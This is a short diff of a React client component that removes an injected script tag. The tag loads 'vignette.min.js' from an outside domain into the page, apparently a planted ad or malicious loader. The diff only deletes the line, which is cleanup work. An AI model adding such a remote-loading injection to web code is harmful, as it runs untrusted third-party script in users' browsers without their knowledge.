@@ -1,5 +1,3 @@
-<script>(function(s){s.dataset.zone='12517732',s.src='https://n6wxm.com/vignette.min.js'})([document.documentElement, document.body].filter(Boolean).pop().appendChild(document.createElement('script')))</script>
-
 'use client';
 
 import React, { useState, useEffect } from 'react';
